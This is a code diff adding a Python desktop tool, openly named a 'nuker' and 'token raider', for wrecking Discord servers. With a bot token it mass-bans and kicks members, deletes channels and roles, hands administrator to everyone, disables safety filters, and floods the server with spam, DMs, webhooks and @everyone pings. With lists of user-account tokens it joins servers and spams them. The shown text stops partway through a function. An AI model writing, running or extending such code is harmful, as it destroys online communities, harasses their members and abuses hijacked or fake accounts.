@@ -1,0 +1,2731 @@
+import customtkinter as ctk
+from tkinter import messagebox
+import tkinter as tk
+import discord
+from discord.ext import commands
+import asyncio
+import threading
+import random
+import aiohttp
+import json
+import os
+import time
+import sys
+import urllib.parse
+
+if sys.platform == "win32":
+    asyncio.set_event_loop_policy(asyncio.WindowsSelectorEventLoopPolicy())
+
+CONFIG_FILE = os.path.join(os.path.dirname(os.path.abspath(__file__)), "config.json")
+
+REQUIRED_KEYS = {
+    "bot_token": "",
+    "server_name": "",
+    "server_icon_url": "",
+    "spam_message": "",
+    "channel_prefix": "",
+    "use_random_emojis": True,
+    "emojis": [],
+    "num_channels": 50,
+    "create_batch_size": 25,
+    "create_delay": 0.01,
+    "num_messages_per_channel": 10,
+    "send_delay": 0.01,
+    "delete_delay": 0.01,
+    "delete_batch_size": 100,
+    "ban_batch_size": 50,
+    "ban_delay": 0.01,
+    "role_delete_batch_size": 50,
+    "role_delete_delay": 0.01,
+    "role_spam_count": 50,
+    "role_spam_names": [],
+    "dm_message": "",
+    "webhook_message": "",
+    "webhook_spam_count": 20,
+}
+
+def load_config():
+    if not os.path.isfile(CONFIG_FILE):
+        save_config(REQUIRED_KEYS)
+        return dict(REQUIRED_KEYS)
+    try:
+        with open(CONFIG_FILE, "r") as f:
+            cfg = json.load(f)
+        if not isinstance(cfg, dict):
+            cfg = {}
+    except (json.JSONDecodeError, OSError):
+        cfg = {}
+    changed = False
+    for key, default in REQUIRED_KEYS.items():
+        if key not in cfg:
+            cfg[key] = default
+            changed = True
+    if changed:
+        save_config(cfg)
+    return cfg
+
+def save_config(cfg):
+    try:
+        with open(CONFIG_FILE, "w") as f:
+            json.dump(cfg, f, indent=4)
+    except OSError:
+        pass
+
+
+class NukerBot:
+    def __init__(self, log_cb, status_cb):
+        self.log = log_cb
+        self.set_status = status_cb
+        self.bot = None
+        self.loop = None
+        self.thread = None
+        self.running = False
+        self.cfg = load_config()
+        self.on_ready_cb = None
+        self.on_message_cb = None
+        self.on_guild_join_cb = None
+        self.on_guild_remove_cb = None
+        self.on_disconnect_cb = None
+        self._current_task = None
+        self._async_task = None
+
+    def reload(self):
+        self.cfg = load_config()
+
+    def start(self, token):
+        if self.running:
+            self.log("already running", "w")
+            return
+        self.running = True
+        self.cfg = load_config()
+        self.cfg["bot_token"] = token
+        save_config(self.cfg)
+        self.thread = threading.Thread(target=self._run, args=(token,), daemon=True)
+        self.thread.start()
+
+    def _run(self, token):
+        self.loop = asyncio.new_event_loop()
+        asyncio.set_event_loop(self.loop)
+        intents = discord.Intents.default()
+        intents.message_content = True
+        intents.members = True
+        self.bot = commands.Bot(command_prefix="!", intents=intents, help_command=None)
+        self._events()
+        self._cmds()
+        try:
+            self.loop.run_until_complete(self.bot.start(token, reconnect=True))
+        except discord.LoginFailure:
+            self.log("bad token", "e")
+            self.running = False
+            self.set_status("bad token", "#ff3333")
+        except Exception as e:
+            self.log(str(e), "e")
+            self.running = False
+            self.set_status("error", "#ff3333")
+        finally:
+            if self.running:
+                self.running = False
+                self.log("connection lost", "e")
+                self.set_status("offline", "#ff3333")
+                if self.on_disconnect_cb:
+                    self.on_disconnect_cb()
+
+    def stop(self):
+        if self.bot and self.running:
+            asyncio.run_coroutine_threadsafe(self.bot.close(), self.loop)
+            self.running = False
+            self.log("disconnected", "i")
+            self.set_status("offline", "#ff3333")
+
+    def get_guilds(self):
+        if not self.bot or not self.running:
+            return []
+        return [(g.id, g.name, g.member_count) for g in self.bot.guilds]
+
+    def cancel_action(self):
+        """Cancel the currently running bot action."""
+        if self._async_task and not self._async_task.done():
+            self.loop.call_soon_threadsafe(self._async_task.cancel)
+            self.log("action cancelled", "w")
+        else:
+            self.log("nothing running to stop", "w")
+
+    def _events(self):
+        @self.bot.event
+        async def on_ready():
+            self.log(f"online as {self.bot.user}", "s")
+            self.log(f"{len(self.bot.guilds)} servers", "i")
+            for g in self.bot.guilds:
+                self.log(f"  {g.name} — {g.member_count} members", "d")
+            self.set_status(f"{self.bot.user}", "#00ff66")
+            if self.on_ready_cb:
+                self.on_ready_cb()
+
+        @self.bot.event
+        async def on_message(message):
+            if self.on_message_cb:
+                self.on_message_cb(message)
+            await self.bot.process_commands(message)
+
+        @self.bot.event
+        async def on_guild_join(guild):
+            self.log(f"bot added to: {guild.name} ({guild.member_count} members)", "s")
+            if self.on_guild_join_cb:
+                self.on_guild_join_cb(guild)
+
+        @self.bot.event
+        async def on_guild_remove(guild):
+            self.log(f"bot removed from: {guild.name}", "w")
+            if self.on_guild_remove_cb:
+                self.on_guild_remove_cb(guild)
+
+        @self.bot.event
+        async def on_disconnect():
+            self.log("connection interrupted — reconnecting...", "w")
+            self.set_status("reconnecting...", "#eab308")
+
+        @self.bot.event
+        async def on_resumed():
+            self.log(f"reconnected as {self.bot.user}", "s")
+            self.set_status(f"{self.bot.user}", "#00ff66")
+            if self.on_ready_cb:
+                self.on_ready_cb()
+
+    def _cmds(self):
+        e = self
+        @self.bot.command(name="nuke")
+        async def _n(ctx):
+            e.log(f"!nuke by {ctx.author} in {ctx.guild.name}", "a")
+            await e._do_nuke(ctx.guild)
+        @self.bot.command(name="banall")
+        async def _b(ctx):
+            e.log(f"!banall by {ctx.author}", "a")
+            await e._ban_all(ctx.guild, ctx.author)
+            e.log("banall done", "s")
+
+
+    async def _del_channels(self, g):
+        chs = list(g.channels)
+        self.log(f"deleting {len(chs)} channels", "i")
+        bs = self.cfg["delete_batch_size"]
+        for i in range(0, len(chs), bs):
+            batch = chs[i:i+bs]
+            res = await asyncio.gather(*[c.delete() for c in batch], return_exceptions=True)
+            for c, r in zip(batch, res):
+                if isinstance(r, Exception):
+                    self.log(f"fail #{c.name}", "e")
+                else:
+                    self.log(f"deleted #{c.name}", "s")
+            await asyncio.sleep(self.cfg["delete_delay"])
+
+    async def _del_roles(self, g):
+        roles = [r for r in g.roles if not r.is_default() and r < g.me.top_role]
+        self.log(f"deleting {len(roles)} roles", "i")
+        bs = self.cfg["role_delete_batch_size"]
+        for i in range(0, len(roles), bs):
+            batch = roles[i:i+bs]
+            res = await asyncio.gather(*[r.delete() for r in batch], return_exceptions=True)
+            for role, r in zip(batch, res):
+                if isinstance(r, Exception):
+                    self.log(f"fail @{role.name}", "e")
+                else:
+                    self.log(f"deleted @{role.name}", "s")
+            await asyncio.sleep(self.cfg["role_delete_delay"])
+
+    async def _rename(self, g):
+        name = self.cfg["server_name"]
+        icon_url = self.cfg.get("server_icon_url", "")
+        try:
+            if icon_url:
+                async with aiohttp.ClientSession() as s:
+                    async with s.get(icon_url) as resp:
+                        if resp.status == 200:
+                            await g.edit(name=name, icon=await resp.read())
+                            self.log("renamed + icon", "s")
+                            return
+            await g.edit(name=name)
+            self.log(f"renamed to {name}", "s")
+        except Exception as e:
+            self.log(f"rename fail: {e}", "e")
+
+    async def _make_channels(self, g):
+        n = self.cfg["num_channels"]
+        self.log(f"creating {n} channels", "i")
+        bs = self.cfg["create_batch_size"]
+        emojis = self.cfg["emojis"]
+        prefix = self.cfg["channel_prefix"]
+        for i in range(0, n, bs):
+            tasks = []
+            for j in range(i, min(i + bs, n)):
+                nm = prefix
+                if self.cfg["use_random_emojis"]:
+                    e = "".join(random.choice(emojis) for _ in range(random.randint(1, 3)))
+                    nm += f"-{e}"
+                tasks.append(g.create_text_channel(nm))
+            res = await asyncio.gather(*tasks, return_exceptions=True)
+            for r in res:
+                if isinstance(r, Exception):
+                    self.log("create fail", "e")
+                else:
+                    self.log(f"created #{r.name}", "s")
+            await asyncio.sleep(self.cfg["create_delay"])
+
+    async def _spam(self, g):
+        chs = list(g.text_channels)
+        waves = self.cfg["num_messages_per_channel"]
+        msg = self.cfg["spam_message"]
+        self.log(f"spamming {len(chs)}ch x{waves}", "i")
+        for w in range(waves):
+            res = await asyncio.gather(*[c.send(msg) for c in chs], return_exceptions=True)
+            ok = sum(1 for r in res if not isinstance(r, Exception))
+            self.log(f"wave {w+1}/{waves} ({ok}/{len(chs)})", "a")
+            await asyncio.sleep(self.cfg["send_delay"])
+
+    async def _kick_bots(self, g):
+        bots = [m for m in g.members if m.bot and m != g.me]
+        if not bots:
+            return
+        self.log(f"kicking {len(bots)} bots", "i")
+        bs = self.cfg["delete_batch_size"]
+        for i in range(0, len(bots), bs):
+            batch = bots[i:i+bs]
+            res = await asyncio.gather(*[m.kick(reason="nuked") for m in batch], return_exceptions=True)
+            for m, r in zip(batch, res):
+                if isinstance(r, Exception):
+                    self.log(f"kick fail {m}", "e")
+                else:
+                    self.log(f"kicked {m}", "s")
+            await asyncio.sleep(self.cfg["delete_delay"])
+
+    async def _ban_all(self, g, author=None):
+        members = [m for m in g.members if m != g.me and m != author]
+        if not members:
+            return
+        self.log(f"banning {len(members)} members", "i")
+        bs = self.cfg["ban_batch_size"]
+        for i in range(0, len(members), bs):
+            batch = members[i:i+bs]
+            res = await asyncio.gather(*[m.ban(reason="nuked") for m in batch], return_exceptions=True)
+            for m, r in zip(batch, res):
+                if isinstance(r, Exception):
+                    self.log(f"ban fail {m}", "e")
+                else:
+                    self.log(f"banned {m}", "s")
+            await asyncio.sleep(self.cfg["ban_delay"])
+
+    async def _role_spam(self, g):
+        n = self.cfg.get("role_spam_count", 50)
+        names = self.cfg.get("role_spam_names", ["nuked", "pwned", "rekt", "owned", "gg"])
+        self.log(f"creating {n} spam roles", "i")
+        for i in range(n):
+            name = random.choice(names)
+            color = discord.Colour(random.randint(0, 0xFFFFFF))
+            try:
+                await g.create_role(name=name, colour=color)
+                self.log(f"role @{name}", "s")
+            except Exception as e:
+                self.log(f"role fail: {e}", "e")
+            await asyncio.sleep(0.3)
+
+    async def _mass_dm(self, g):
+        msg = self.cfg.get("dm_message", "you got nuked lol")
+        members = [m for m in g.members if not m.bot and m != g.me]
+        self.log(f"dming {len(members)} members", "i")
+        for m in members:
+            try:
+                await m.send(msg)
+                self.log(f"dmed {m}", "s")
+            except:
+                self.log(f"dm fail {m}", "e")
+            await asyncio.sleep(1)
+
+    async def _webhook_spam(self, g):
+        msg = self.cfg.get("webhook_message", "@everyone nuked")
+        count = self.cfg.get("webhook_spam_count", 20)
+        chs = list(g.text_channels)
+        self.log(f"webhook spamming {len(chs)} channels", "i")
+        for ch in chs:
+            try:
+                wh = await ch.create_webhook(name="nuked")
+                for i in range(count):
+                    await wh.send(msg)
+                self.log(f"webhook #{ch.name}", "s")
+            except Exception as e:
+                self.log(f"webhook fail #{ch.name}", "e")
+            await asyncio.sleep(0.5)
+
+    async def _del_emojis(self, g):
+        emojis = list(g.emojis)
+        self.log(f"deleting {len(emojis)} emojis", "i")
+        for e in emojis:
+            try:
+                await e.delete()
+                self.log(f"deleted emoji :{e.name}:", "s")
+            except Exception as ex:
+                self.log(f"emoji fail :{e.name}:", "e")
+            await asyncio.sleep(0.3)
+
+    async def _del_stickers(self, g):
+        stickers = list(g.stickers)
+        self.log(f"deleting {len(stickers)} stickers", "i")
+        for s in stickers:
+            try:
+                await s.delete()
+                self.log(f"deleted sticker {s.name}", "s")
+            except Exception as ex:
+                self.log(f"sticker fail {s.name}", "e")
+            await asyncio.sleep(0.3)
+
+    async def _del_invites(self, g):
+        try:
+            invites = await g.invites()
+            self.log(f"revoking {len(invites)} invites", "i")
+            for inv in invites:
+                try:
+                    await inv.delete()
+                    self.log(f"revoked {inv.code}", "s")
+                except:
+                    self.log(f"invite fail {inv.code}", "e")
+                await asyncio.sleep(0.2)
+        except Exception as e:
+            self.log(f"invite list fail: {e}", "e")
+
+    async def _unban_all(self, g):
+        try:
+            bans = [entry async for entry in g.bans()]
+            self.log(f"unbanning {len(bans)} users", "i")
+            for entry in bans:
+                try:
+                    await g.unban(entry.user)
+                    self.log(f"unbanned {entry.user}", "s")
+                except:
+                    self.log(f"unban fail {entry.user}", "e")
+                await asyncio.sleep(0.3)
+        except Exception as e:
+            self.log(f"unban list fail: {e}", "e")
+
+    async def _nick_all(self, g):
+        nick = self.cfg.get("server_name", "nuked")
+        members = [m for m in g.members if m != g.me]
+        self.log(f"nicknaming {len(members)} members", "i")
+        for m in members:
+            try:
+                await m.edit(nick=nick)
+                self.log(f"nicked {m}", "s")
+            except:
+                self.log(f"nick fail {m}", "e")
+            await asyncio.sleep(0.4)
+
+    async def _channel_flood(self, g):
+        n = self.cfg.get("num_channels", 20)
+        prefix = self.cfg.get("channel_prefix", "nuked")
+        self.log(f"flooding {n} text + {n} voice channels", "i")
+        tasks = []
+        for i in range(n):
+            tasks.append(g.create_text_channel(f"{prefix}-{i}"))
+            tasks.append(g.create_voice_channel(f"{prefix}-{i}"))
+        res = await asyncio.gather(*tasks, return_exceptions=True)
+        ok = sum(1 for r in res if not isinstance(r, Exception))
+        self.log(f"flooded {ok}/{len(tasks)} channels", "s")
+
+    async def _prune_members(self, g):
+        try:
+            pruned = await g.prune_members(days=1, reason="nuked")
+            self.log(f"pruned {pruned} inactive members", "s")
+        except Exception as e:
+            self.log(f"prune fail: {e}", "e")
+
+    async def _slowmode_lock(self, g):
+        chs = list(g.text_channels)
+        self.log(f"locking {len(chs)} channels with 6h slowmode", "i")
+        for ch in chs:
+            try:
+                await ch.edit(slowmode_delay=21600)
+                self.log(f"locked #{ch.name}", "s")
+            except Exception as e:
+                self.log(f"lock fail #{ch.name}", "e")
+            await asyncio.sleep(0.2)
+
+    async def _mention_storm(self, g):
+        chs = list(g.text_channels)
+        waves = self.cfg.get("num_messages_per_channel", 5)
+        self.log(f"mention storming {len(chs)} channels x{waves}", "i")
+        for w in range(waves):
+            tasks = [ch.send("@everyone @here GET NUKED ðŸ’€") for ch in chs]
+            res = await asyncio.gather(*tasks, return_exceptions=True)
+            ok = sum(1 for r in res if not isinstance(r, Exception))
+            self.log(f"storm wave {w+1}/{waves} ({ok}/{len(chs)})", "a")
+            await asyncio.sleep(self.cfg.get("send_delay", 0.5))
+
+    async def _do_nuke(self, g):
+        self.log("â”€â”€ NUKE STARTED â”€â”€", "a")
+        await self._kick_bots(g)
+        await self._del_roles(g)
+        await self._del_channels(g)
+        await self._rename(g)
+        await self._make_channels(g)
+        await self._spam(g)
+        self.log("â”€â”€ NUKE DONE â”€â”€", "s")
+
+    async def _reset(self, g):
+        await self._del_channels(g)
+        await self._del_roles(g)
+        await g.edit(name="Rebuilt")
+        await g.create_text_channel("general")
+        await g.create_voice_channel("General")
+        self.log("reset done", "s")
+
+    async def _server_info(self, g):
+        self.log("â”€â”€ SERVER INFO â”€â”€", "a")
+        self.log(f"  name: {g.name}", "i")
+        self.log(f"  id: {g.id}", "i")
+        self.log(f"  owner: {g.owner}", "i")
+        self.log(f"  members: {g.member_count}", "i")
+        self.log(f"  channels: {len(g.channels)} ({len(g.text_channels)} text, "
+                 f"{len(g.voice_channels)} voice, {len(g.categories)} cats)", "i")
+        self.log(f"  roles: {len(g.roles)}", "i")
+        self.log(f"  emojis: {len(g.emojis)}", "i")
+        self.log(f"  boosts: lv{g.premium_tier} ({g.premium_subscription_count} boosts)", "i")
+        self.log(f"  verification: {g.verification_level}", "i")
+        self.log(f"  created: {g.created_at.strftime('%Y-%m-%d %H:%M')}", "i")
+        bans = [b async for b in g.bans(limit=1)]
+        try:
+            ban_list = [b async for b in g.bans()]
+            self.log(f"  bans: {len(ban_list)}", "i")
+        except:
+            self.log(f"  bans: no permission", "w")
+        self.log("â”€â”€ END INFO â”€â”€", "a")
+
+    async def _grant_admin(self, g):
+        perm = discord.Permissions(administrator=True)
+        name = self.cfg.get("server_name", "admin")
+        self.log(f"creating admin role '{name}'...", "i")
+        try:
+            role = await g.create_role(
+                name=name, permissions=perm,
+                color=discord.Color.red(), hoist=False, mentionable=False)
+            self.log(f"created admin role @{role.name} (id: {role.id})", "s")
+            assigned = 0
+            members = [m for m in g.members if m != g.me]
+            for m in members:
+                try:
+                    await m.add_roles(role)
+                    assigned += 1
+                except:
+                    pass
+                await asyncio.sleep(0.2)
+            self.log(f"assigned admin to {assigned}/{len(members)} members", "s")
+        except Exception as e:
+            self.log(f"admin role fail: {e}", "e")
+
+    async def _kick_all(self, g):
+        members = [m for m in g.members if m != g.me and m != g.owner
+                   and m.top_role < g.me.top_role]
+        self.log(f"kicking {len(members)} members", "i")
+        kicked = 0
+        for m in members:
+            try:
+                await m.kick(reason="nuked")
+                kicked += 1
+                self.log(f"kicked {m}", "s")
+            except Exception as e:
+                self.log(f"kick fail {m}", "e")
+            await asyncio.sleep(0.3)
+        self.log(f"kick done — {kicked}/{len(members)}", "s" if kicked else "w")
+
+    async def _corrupt_server(self, g):
+        """Change name, icon delete, set explicit content filter off, etc."""
+        corruptions = 0
+        try:
+            await g.edit(name="â˜ ï¸" * 20)
+            corruptions += 1
+            self.log("server name corrupted  ok", "s")
+        except Exception as e:
+            self.log(f"name corrupt fail: {e}", "e")
+        try:
+            await g.edit(description="NUKED" * 50 if "COMMUNITY" in str(g.features) else None)
+            corruptions += 1
+        except:
+            pass
+        try:
+            await g.edit(verification_level=discord.VerificationLevel.highest)
+            corruptions += 1
+            self.log("verification set to max  ok", "s")
+        except:
+            pass
+        try:
+            await g.edit(explicit_content_filter=discord.ContentFilter.disabled)
+            corruptions += 1
+            self.log("content filter disabled  ok", "s")
+        except:
+            pass
+        try:
+            await g.edit(icon=None, banner=None)
+            corruptions += 1
+            self.log("icon & banner removed  ok", "s")
+        except:
+            pass
+        try:
+            await g.edit(community=False)
+            self.log("community disabled  ok", "s")
+        except:
+            pass
+        self.log(f"corruption done — {corruptions} changes", "s" if corruptions else "w")
+
+    def run_action(self, name, guild_id=None):
+        if not self.running or not self.bot:
+            self.log("not connected", "w")
+            return
+        if self._async_task and not self._async_task.done():
+            self.log("action already running — stop it first", "w")
+            return
+        g = self.bot.get_guild(guild_id) if guild_id else (self.bot.guilds[0] if self.bot.guilds else None)
+        if not g:
+            self.log("no server selected", "w")
+            return
+        coros = {
+            "nuke":          lambda: self._do_nuke(g),
+            "banall":        lambda: self._ban_all(g, g.me),
+            "reset":         lambda: self._reset(g),
+            "del_channels":  lambda: self._del_channels(g),
+            "del_roles":     lambda: self._del_roles(g),
+            "mk_channels":   lambda: self._make_channels(g),
+            "spam":          lambda: self._spam(g),
+            "role_spam":     lambda: self._role_spam(g),
+            "mass_dm":       lambda: self._mass_dm(g),
+            "webhook_spam":  lambda: self._webhook_spam(g),
+            "del_emojis":    lambda: self._del_emojis(g),
+            "del_stickers":  lambda: self._del_stickers(g),
+            "del_invites":   lambda: self._del_invites(g),
+            "unban_all":     lambda: self._unban_all(g),
+            "nick_all":      lambda: self._nick_all(g),
+            "channel_flood": lambda: self._channel_flood(g),
+            "prune":         lambda: self._prune_members(g),
+            "slowmode_lock": lambda: self._slowmode_lock(g),
+            "mention_storm": lambda: self._mention_storm(g),
+            "server_info":   lambda: self._server_info(g),
+            "grant_admin":   lambda: self._grant_admin(g),
+            "kick_all":      lambda: self._kick_all(g),
+            "corrupt":       lambda: self._corrupt_server(g),
+        }
+        if name in coros:
+            engine = self
+            async def _wrapped(fn=coros[name]):
+                engine._async_task = asyncio.current_task()
+                try:
+                    await fn()
+                except asyncio.CancelledError:
+                    self.log("stopped", "w")
+                finally:
+                    engine._async_task = None
+            self._current_task = asyncio.run_coroutine_threadsafe(_wrapped(), self.loop)
+
+
+DISCORD_API = "https://discord.com/api/v10"
+
+class TokenRaider:
+    def __init__(self, log_cb):
+        self.log = log_cb
+        self.tokens: list[str] = []
+        self.valid: list[str] = []
+        self.loop = None
+        self.thread = None
+        self._current_task = None
+        self._async_task = None
+
+    def cancel_action(self):
+        if self._async_task and not self._async_task.done():
+            self.loop.call_soon_threadsafe(self._async_task.cancel)
+            self.log("raid action cancelled", "w")
+        else:
+            self.log("nothing running to stop", "w")
+
+    def _ensure_loop(self):
+        if self.loop and self.loop.is_running():
+            return
+        self.loop = asyncio.new_event_loop()
+        self.thread = threading.Thread(target=self.loop.run_forever, daemon=True)
+        self.thread.start()
+
+    def run(self, coro):
+        self._ensure_loop()
+        raider = self
+        async def _wrapped():
+            raider._async_task = asyncio.current_task()
+            try:
+                await coro
+            except asyncio.CancelledError:
+                self.log("stopped", "w")
+            finally:
+                raider._async_task = None
+        self._current_task = asyncio.run_coroutine_threadsafe(_wrapped(), self.loop)
+
+    def _headers(self, token):
+        return {
+            "Authorization": token,
+            "Content-Type": "application/json",
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
+                          "AppleWebKit/537.36 (KHTML, like Gecko) "
+                          "Chrome/124.0.0.0 Safari/537.36",
+            "X-Discord-Locale": "en-US",
+            "X-Discord-Timezone": "America/New_York",
+        }
+
+    async def _handle_rate_limit(self, resp, label):
+        if resp.status == 429:
+            try:
+                body = await resp.json()
+                wait = body.get("retry_after", 5)
+            except Exception:
+                wait = 5
+            self.log(f"  {label} rate limited — waiting {wait:.1f}s", "w")
+            await asyncio.sleep(wait)
+            return True
+        return False
+
+    async def _error_reason(self, resp):
+        try:
+            body = await resp.json()
+            if "message" in body:
+                return body["message"]
+        except Exception:
+            pass
+        return str(resp.status)
+
+    async def check_tokens(self, tokens):
+        self.tokens = [t.strip() for t in tokens if t.strip()]
+        self.valid = []
+        self.log(f"checking {len(self.tokens)} tokens...", "i")
+        async with aiohttp.ClientSession() as session:
+            for t in self.tokens:
+                try:
+                    async with session.get(f"{DISCORD_API}/users/@me",
+                                           headers=self._headers(t)) as resp:
+                        if resp.status == 200:
+                            data = await resp.json()
+                            name = f"{data['username']}#{data.get('discriminator', '0')}"
+                            self.log(f"   ok {name}", "s")
+                            self.valid.append(t)
+                        else:
+                            self.log(f"  no invalid ({resp.status})", "e")
+                except Exception as e:
+                    self.log(f"  no error: {e}", "e")
+                await asyncio.sleep(0.3)
+        self.log(f"{len(self.valid)}/{len(self.tokens)} valid", "s" if self.valid else "w")
+
+    async def fetch_guilds(self):
+        """Fetch all guilds visible to the first valid token."""
+        if not self.valid:
+            return []
+        async with aiohttp.ClientSession() as session:
+            try:
+                async with session.get(f"{DISCORD_API}/users/@me/guilds",
+                                       headers=self._headers(self.valid[0])) as resp:
+                    if resp.status == 200:
+                        data = await resp.json()
+                        return [(g["id"], g["name"], g.get("icon")) for g in data]
+            except Exception:
+                pass
+        return []
+
+    async def fetch_channels(self, guild_id):
+        """Fetch all channels in a guild via first valid token."""
+        if not self.valid:
+            return []
+        async with aiohttp.ClientSession() as session:
+            try:
+                async with session.get(f"{DISCORD_API}/guilds/{guild_id}/channels",
+                                       headers=self._headers(self.valid[0])) as resp:
+                    if resp.status == 200:
+                        data = await resp.json()
+                        result = []
+                        for ch in sorted(data, key=lambda c: c.get("position", 0)):
+                            ctype = ch.get("type", 0)
+                            prefix = {"0": "#", "2": "ðŸ”Š", "4": "ðŸ“", "5": "ðŸ“¢"
+                                      }.get(str(ctype), "#")
+                            result.append((ch["id"], f"{prefix} {ch['name']}", ctype))
+                        return result
+            except Exception:
+                pass
+        return []
+
+    async def fetch_messages(self, channel_id, limit=25):
+        """Fetch recent messages from a channel."""
+        if not self.valid:
+            return []
+        async with aiohttp.ClientSession() as session:
+            try:
+                async with session.get(
+                    f"{DISCORD_API}/channels/{channel_id}/messages?limit={limit}",
+                    headers=self._headers(self.valid[0])) as resp:
+                    if resp.status == 200:
+                        data = await resp.json()
+                        result = []
+                        for m in data:
+                            author = m.get("author", {}).get("username", "?")
+                            content = m.get("content", "")[:50]
+                            if not content and m.get("embeds"):
+                                content = "[embed]"
+                            if not content and m.get("attachments"):
+                                content = "[attachment]"
+                            if not content:
+                                content = "[empty]"
+                            result.append((m["id"], f"{author}: {content}"))
+                        return result
+            except Exception:
+                pass
+        return []
+
+    async def join_server(self, invite_code):
+        code = invite_code.split("/")[-1].strip()
+        if not code:
+            self.log("no invite code", "w"); return
+        self.log(f"joining {len(self.valid)} tokens â†’ {code}", "i")
+        joined = 0
+        async with aiohttp.ClientSession() as session:
+            for i, t in enumerate(self.valid):
+                tag = f"[{i+1}/{len(self.valid)}]"
+                for attempt in range(3):
+                    try:
+                        hdrs = self._headers(t)
+                        async with session.post(f"{DISCORD_API}/invites/{code}",
+                                                headers=hdrs) as resp:
+                            if resp.status == 200:
+                                try:
+                                    data = await resp.json()
+                                    gname = data.get("guild", {}).get("name", "")
+                                    self.log(f"  {tag} joined {gname}  ok", "s")
+                                except Exception:
+                                    self.log(f"  {tag} joined  ok", "s")
+                                joined += 1
+                                break
+                            elif await self._handle_rate_limit(resp, tag):
+                                continue
+                            else:
+                                reason = await self._error_reason(resp)
+                                self.log(f"  {tag} fail — {reason}", "e")
+                                break
+                    except Exception as e:
+                        self.log(f"  {tag} error: {e}", "e")
+                        break
+                await asyncio.sleep(1.5)
+        self.log(f"join done — {joined}/{len(self.valid)} joined", "s" if joined else "w")
+
+    async def _do_post(self, session, token, cid, message):
+        try:
+            async with session.post(f"{DISCORD_API}/channels/{cid}/messages",
+                                    headers=self._headers(token),
+                                    json={"content": message}) as resp:
+                return resp.status in (200, 201)
+        except:
+            return False
+
+    async def spam_channel(self, channel_id, message, count=10):
+        cid = channel_id.strip()
+        if not cid or not message:
+            self.log("need channel ID and message", "w"); return
+        self.log(f"spamming {cid} x{count} with {len(self.valid)} tokens", "i")
+        async with aiohttp.ClientSession() as session:
+            for wave in range(count):
+                results = await asyncio.gather(
+                    *[self._do_post(session, t, cid, message) for t in self.valid],
+                    return_exceptions=True)
+                ok = sum(1 for r in results if r is True)
+                self.log(f"  wave {wave+1}/{count} — {ok}/{len(self.valid)}", "a")
+                await asyncio.sleep(0.8)
+        self.log("spam complete", "s")
+
+    async def leave_server(self, guild_id):
+        gid = guild_id.strip()
+        if not gid:
+            self.log("need server ID", "w"); return
+        self.log(f"leaving {gid} with {len(self.valid)} tokens", "i")
+        left = 0
+        async with aiohttp.ClientSession() as session:
+            for i, t in enumerate(self.valid):
+                tag = f"[{i+1}/{len(self.valid)}]"
+                for attempt in range(3):
+                    try:
+                        async with session.delete(f"{DISCORD_API}/users/@me/guilds/{gid}",
+                                                  headers=self._headers(t)) as resp:
+                            if resp.status == 204:
+                                self.log(f"  {tag} left  ok", "s")
+                                left += 1
+                                break
+                            elif await self._handle_rate_limit(resp, tag):
+                                continue
+                            else:
+                                reason = await self._error_reason(resp)
+                                self.log(f"  {tag} fail — {reason}", "e")
+                                break
+                    except Exception as e:
+                        self.log(f"  {tag} error: {e}", "e")
+                        break
+                await asyncio.sleep(0.8)
+        self.log(f"leave done — {left}/{len(self.valid)} left", "s" if left else "w")
+
+    async def change_nicks(self, guild_id, nickname):
+        gid = guild_id.strip()
+        if not gid:
+            self.log("need server ID", "w"); return
+        self.log(f"nicking in {gid} â†’ '{nickname}'", "i")
+        async with aiohttp.ClientSession() as session:
+            for i, t in enumerate(self.valid):
+                try:
+                    async with session.patch(f"{DISCORD_API}/guilds/{gid}/members/@me",
+                                             headers=self._headers(t),
+                                             json={"nick": nickname}) as resp:
+                        if resp.status == 200:
+                            self.log(f"  [{i+1}] nicked  ok", "s")
+                        else:
+                            self.log(f"  [{i+1}] fail ({resp.status})", "e")
+                except Exception as e:
+                    self.log(f"  [{i+1}] error: {e}", "e")
+                await asyncio.sleep(0.5)
+        self.log("nick complete", "s")
+
+    async def react_spam(self, channel_id, message_id, emojis=None):
+        cid, mid = channel_id.strip(), message_id.strip()
+        if not cid or not mid:
+            self.log("need channel ID and message ID", "w"); return
+        if not emojis:
+            emojis = ["ðŸ’€", "ðŸ”¥", "ðŸ’£", "â˜ ï¸", "ðŸ–•", "ðŸ‘Ž", "ðŸ¤¡", "ðŸ˜ˆ"]
+        self.log(f"react spamming msg {mid}", "i")
+        async with aiohttp.ClientSession() as session:
+            for emoji in emojis:
+                enc = urllib.parse.quote(emoji)
+                for i, t in enumerate(self.valid):
+                    try:
+                        async with session.put(
+                            f"{DISCORD_API}/channels/{cid}/messages/{mid}/reactions/{enc}/@me",
+                            headers=self._headers(t)) as resp:
+                            if resp.status in (200, 204):
+                                self.log(f"  [{i+1}] {emoji}  ok", "s")
+                            else:
+                                self.log(f"  [{i+1}] fail ({resp.status})", "e")
+                    except:
+                        pass
+                    await asyncio.sleep(0.4)
+        self.log("react spam complete", "s")
+
+    async def thread_spam(self, channel_id, name, count=10):
+        cid = channel_id.strip()
+        if not cid:
+            self.log("need channel ID", "w"); return
+        self.log(f"threading {cid} x{count}", "i")
+        async with aiohttp.ClientSession() as session:
+            for i, t in enumerate(self.valid):
+                for j in range(count):
+                    try:
+                        async with session.post(f"{DISCORD_API}/channels/{cid}/messages",
+                                                headers=self._headers(t),
+                                                json={"content": f"{name} {j}"}) as resp:
+                            if resp.status in (200, 201):
+                                msg_data = await resp.json()
+                                async with session.post(
+                                    f"{DISCORD_API}/channels/{cid}/messages/{msg_data['id']}/threads",
+                                    headers=self._headers(t),
+                                    json={"name": f"{name}-{j}", "auto_archive_duration": 1440}
+                                ) as tr:
+                                    if tr.status in (200, 201):
+                                        self.log(f"  [{i+1}] thread {j}  ok", "s")
+                                    else:
+                                        self.log(f"  [{i+1}] fail ({tr.status})", "e")
+                    except Exception as e:
+                        self.log(f"  [{i+1}] error: {e}", "e")
+                    await asyncio.sleep(0.6)
+        self.log("thread spam complete", "s")
+
+    async def mass_ping(self, channel_id, count=10):
+        cid = channel_id.strip()
+        if not cid:
+            self.log("need channel ID", "w"); return
+        msg = "@everyone @here ðŸ’€ðŸ”¥ RAIDED ðŸ”¥ðŸ’€"
+        self.log(f"pinging {cid} x{count}", "i")
+        async with aiohttp.ClientSession() as session:
+            for wave in range(count):
+                results = await asyncio.gather(
+                    *[self._do_post(session, t, cid, msg) for t in self.valid],
+                    return_exceptions=True)
+                ok = sum(1 for r in results if r is True)
+                self.log(f"  wave {wave+1}/{count} — {ok}/{len(self.valid)}", "a")
